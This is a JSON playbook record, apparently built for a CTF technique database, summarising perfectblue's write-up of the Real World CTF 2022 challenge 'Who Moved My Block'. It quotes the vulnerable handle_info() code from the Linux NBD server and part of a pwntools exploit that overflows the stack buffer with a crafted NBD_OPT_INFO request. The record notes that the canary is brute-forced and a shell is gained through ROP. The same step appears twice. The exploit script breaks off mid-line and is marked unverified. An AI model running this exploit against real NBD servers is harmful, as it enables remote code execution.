@@ -1,0 +1,128 @@
+{
+  "id": "perfectblue-ctf-writeups-8341945605b3",
+  "technique_id": "TECH-2ABF622149D02A74",
+  "name": "Who Moved My Block",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "2022",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "On Linux, network block device (NBD) is a network protocol that can be used to forward a block device (typically a hard disk or partition) from one machine to a second machine. As an example, a local machine can access a hard disk drive that is attached to another computer. https://github.com/NetworkBlockDevice/nbd",
+  "concept": "On Linux, network block device (NBD) is a network protocol that can be used to forward a block device (typically a hard disk or partition) from one machine to a second machine. As an example, a local machine can access a hard disk drive that is attached to another computer. https://github.com/NetworkBlockDevice/nbd",
+  "objective": "Reproduce the documented solution for Who Moved My Block and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Write-up"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "perfectblue/ctf-writeups",
+    "url": "https://github.com/perfectblue/ctf-writeups/blob/db9b964bf35c210567ea508383e91a9c423adaee/2022/realworld-ctf-2022/who-moved-my-block/README.md",
+    "author": "perfectblue",
+    "license": "not stated",
+    "path": "2022/realworld-ctf-2022/who-moved-my-block/README.md",
+    "commit": "db9b964bf35c210567ea508383e91a9c423adaee",
+    "retrieved_at": "2026-11-26T13:51:25.741913+00:00",
+    "content_sha256": "65495570a33bc086e099236f508fe803a2d5c695147f0cc99e1e0b792ae0c40a",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "2be91bd1b953cf573c0b788cb9061565fe09cc1440cf86d8ce4a85bbea387cef",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 0,
+      "passed": 0,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/perfectblue/ctf-writeups/blob/db9b964bf35c210567ea508383e91a9c423adaee/2022/realworld-ctf-2022/who-moved-my-block/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/perfectblue/ctf-writeups/blob/db9b964bf35c210567ea508383e91a9c423adaee/2022/realworld-ctf-2022/who-moved-my-block/README.md"
+  ],
+  "source_repository": "perfectblue/ctf-writeups",
+  "author": "perfectblue",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:51:25.741937+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Who Moved My Block",
+      "buffer_overflow",
+      "2022"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "write-up",
+      "phase": "analysis",
+      "title": "Write-up",
+      "action": "Zero-day challenge in Linux network block device. There is a buffer overflow in handle_info() function. Both len and namelen can be controlled by an attacker, so socket_read() lead to a stack overflow. Thanks to the daemonized fork server, we can brute-force the stack canary and get a shell with ROP.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "static bool handle_info(CLIENT* client, uint32_t opt, GArray* servers, uint32_t cflags) {\n\tuint32_t namelen, len;\n\tchar *name;\n\tint i;\n\tSERVER *server = NULL;\n\tuint16_t n_requests;\n\tuint16_t request;\n\tchar buf[1024];\n\tbool sent_export = false;\n\tuint32_t reptype = NBD_REP_ERR_UNKNOWN;\n\tchar *msg = \"Export unknown\";\n\n\tsocket_read(client, &len, sizeof(len));\n\tlen = htonl(len);\n\tsocket_read(client, &namelen, sizeof(namelen));\n\tnamelen = htonl(namelen);\n\tif(namelen > (len - 6)) {\n\t\tsend_reply(client, opt, NBD_REP_ERR_INVALID, -1, \"An OPT_INFO request cannot be smaller than the length of the name + 6\");\n\t\tsocket_read(client, buf, len - sizeof(namelen));\n\t}\n\n    // ...",
+      "language": "c",
+      "tool": "",
+      "expected": "# Exploit written by jinmo123\nfrom pwn import *\nimport multiprocessing\n\ncontext.log_level = \"error\"\ncontext.arch = \"amd64\"\n\ndef trial(args):\n    (payload, oracle) = args\n    con = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    con = remote(\"{target_ip}\", 49191)\n\n    con.send(\n        flat(\n            p32(1, endian=\"big\") + b\"IHAVEOPT\",\n            # NBD_OPT_INFO to trigger handle_info\n            p32(6, endian=\"big\"),\n            p32(len(payload) + 4, endian=\"big\"),  # len\n            p32(0x2000, endian=\"big\"),  # namelen\n            payload,\n            b\"x\" * 0x2000,\n            p16(0),\n        )\n    )\n    if oracle is None:\n        return con\n    con.send(\n        b\"IHAVEOPT\" + p32(5, endian=\"big\") + p32(0, endian=\"big\") * 2,\n    )\n    try:\n        con.shutdown(socket.SHUT_WR)\n    except:\n        pass\n    payload = b\"\"\n    while True:\n        try:\n            chunk = con.recv(1024)\n        except:\n            break\n        if not chunk:\n            break\n        payload",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "write-up",
+      "phase": "analysis",
+      "title": "Write-up",
+      "action": "Zero-day challenge in Linux network block device. There is a buffer overflow in handle_info() function. Both len and namelen can be controlled by an attacker, so socket_read() lead to a stack overflow. Thanks to the daemonized fork server, we can brute-force the stack canary and get a shell with ROP.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "static bool handle_info(CLIENT* client, uint32_t opt, GArray* servers, uint32_t cflags) {\n\tuint32_t namelen, len;\n\tchar *name;\n\tint i;\n\tSERVER *server = NULL;\n\tuint16_t n_requests;\n\tuint16_t request;\n\tchar buf[1024];\n\tbool sent_export = false;\n\tuint32_t reptype = NBD_REP_ERR_UNKNOWN;\n\tchar *msg = \"Export unknown\";\n\n\tsocket_read(client, &len, sizeof(len));\n\tlen = htonl(len);\n\tsocket_read(client, &namelen, sizeof(namelen));\n\tnamelen = htonl(namelen);\n\tif(namelen > (len - 6)) {\n\t\tsend_reply(client, opt, NBD_REP_ERR_INVALID, -1, \"An OPT_INFO request cannot be smaller than the length of the name + 6\");\n\t\tsocket_read(client, buf, len - sizeof(namelen));\n\t}\n\n    // ...",
+      "language": "c",
+      "tool": "",
+      "expected": "# Exploit written by jinmo123\nfrom pwn import *\nimport multiprocessing\n\ncontext.log_level = \"error\"\ncontext.arch = \"amd64\"\n\ndef trial(args):\n    (payload, oracle) = args\n    con = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    con = remote(\"{target_ip}\", 49191)\n\n    con.send(\n        flat(\n            p32(1, endian=\"big\") + b\"IHAVEOPT\",\n            # NBD_OPT_INFO to trigger handle_info\n            p32(6, endian=\"big\"),\n            p32(len(payload) + 4, endian=\"big\"),  # len\n            p32(0x2000, endian=\"big\"),  # namelen\n            payload,\n            b\"x\" * 0x2000,\n            p16(0),\n        )\n    )\n    if oracle is None:\n        return con\n    con.send(\n        b\"IHAVEOPT\" + p32(5, endian=\"big\") + p32(0, endian=\"big\") * 2,\n    )\n    try:\n        con.shutdown(socket.SHUT_WR)\n    except:\n        pass\n    payload = b\"\"\n    while True:\n        try:\n            chunk = con.recv(1024)\n        except:\n            break\n        if not chunk:\n            break\n        payload",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:51:26.082495+00:00",
+  "updated_at": "2026-11-26T13:51:26.082510+00:00"
+}
